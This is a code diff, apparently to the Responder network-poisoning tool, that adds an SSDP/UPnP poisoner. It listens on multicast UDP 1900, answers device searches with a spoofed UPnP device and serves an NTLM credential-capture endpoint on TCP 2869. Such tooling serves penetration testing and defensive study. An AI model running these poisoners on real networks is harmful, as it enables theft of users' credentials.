@@ -157,6 +157,12 @@ def create_parser():
         default=False,
         help="Enable WS-Discovery poisoning (UDP 3702). Spoofs ProbeMatch/ResolveMatch and serves an NTLM capture endpoint on TCP 5357.")
 
+    poisoning.add_option('--ssdp',
+        action="store_true",
+        dest="SSDP_On_Off",
+        default=False,
+        help="Enable SSDP/UPnP poisoning (UDP 1900). Answers M-SEARCH with a UPnP device pointing at an NTLM capture endpoint on TCP 2869.")
+
     poisoning.add_option('-t', '--ttl',
         action="store",
         dest="TTL",
@@ -521,6 +527,36 @@ class ThreadingUDPWSDServer(ThreadingMixIn, UDPServer):
 		UDPServer.server_bind(self)
 
 
+class ThreadingUDPSSDPServer(ThreadingMixIn, UDPServer):
+	def server_bind(self):
+		MADDR  = "239.255.255.250"
+		MADDR6 = 'ff02::c'
+		self.socket.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+		self.socket.setsockopt(socket.IPPROTO_IP, socket.IP_MULTICAST_TTL, 255)
+		Join = self.socket.setsockopt(socket.IPPROTO_IP, socket.IP_ADD_MEMBERSHIP, socket.inet_aton(MADDR) + settings.Config.IP_aton)
+
+		#IPV6:
+		if Have_IPv6:
+			mreq = socket.inet_pton(socket.AF_INET6, MADDR6) + struct.pack('@I', if_nametoindex2(settings.Config.Interface))
+			self.socket.setsockopt(socket.IPPROTO_IPV6, socket.IPV6_JOIN_GROUP, mreq)
+		if OsInterfaceIsSupported():
+			try:
+				if settings.Config.Bind_To_ALL:
+					pass
+				else:
+					if (sys.version_info > (3, 0)):
+						self.socket.setsockopt(socket.SOL_SOCKET, 25, bytes(settings.Config.Interface+'\0', 'utf-8'))
+						if Have_IPv6:
+							self.socket.setsockopt(socket.IPPROTO_IPV6, socket.IPV6_V6ONLY, False)
+					else:
+						self.socket.setsockopt(socket.SOL_SOCKET, 25, settings.Config.Interface+'\0')
+						if Have_IPv6:
+							self.socket.setsockopt(socket.IPPROTO_IPV6, socket.IPV6_V6ONLY, False)
+			except:
+				pass
+		UDPServer.server_bind(self)
+
+
 ThreadingUDPServer.allow_reuse_address = 1
 if Have_IPv6:
 	ThreadingUDPServer.address_family = socket.AF_INET6
@@ -540,6 +576,10 @@ if Have_IPv6:
 ThreadingUDPWSDServer.allow_reuse_address = 1
 if Have_IPv6:
 	ThreadingUDPWSDServer.address_family = socket.AF_INET6
+
+ThreadingUDPSSDPServer.allow_reuse_address = 1
+if Have_IPv6:
+	ThreadingUDPSSDPServer.address_family = socket.AF_INET6
 
 ThreadingTCPServerAuth.allow_reuse_address = 1
 if Have_IPv6:
@@ -572,6 +612,13 @@ def serve_LLMNR_poisoner(host, port, handler):
 def serve_WSD_poisoner(host, port, handler):
 	try:
 		server = ThreadingUDPWSDServer(('', port), handler)
+		server.serve_forever()
+	except:
+		print(color("[!] ", 1, 1) + "Error starting UDP server on port " + str(port) + ", check permissions or other servers running.")
+
+def serve_SSDP_poisoner(host, port, handler):
+	try:
+		server = ThreadingUDPSSDPServer(('', port), handler)
 		server.serve_forever()
 	except:
 		print(color("[!] ", 1, 1) + "Error starting UDP server on port " + str(port) + ", check permissions or other servers running.")
@@ -677,6 +724,14 @@ def main():
 		    threads.append(Thread(target=serve_WSD_poisoner, args=('', 3702, WSD,)))
 		    # Device metadata / NTLM capture endpoint advertised in WSD XAddrs.
 		    threads.append(Thread(target=serve_thread_tcp, args=(settings.Config.Bind_To, 5357, HTTP,)))
+
+		# SSDP / UPnP Poisoner (disabled by default, enable with --ssdp)
+		if settings.Config.SSDP_On_Off:
+		    from poisoners.SSDP import SSDP
+		    from servers.HTTP import HTTP
+		    threads.append(Thread(target=serve_SSDP_poisoner, args=('', 1900, SSDP,)))
+		    # UPnP device-description / NTLM capture endpoint advertised in SSDP LOCATION.
+		    threads.append(Thread(target=serve_thread_tcp, args=(settings.Config.Bind_To, 2869, HTTP,)))
 
 		#// Vintage Responder BOWSER module, now disabled by default.
 		#// Generate to much noise & easily detectable on the network when in analyze mode.
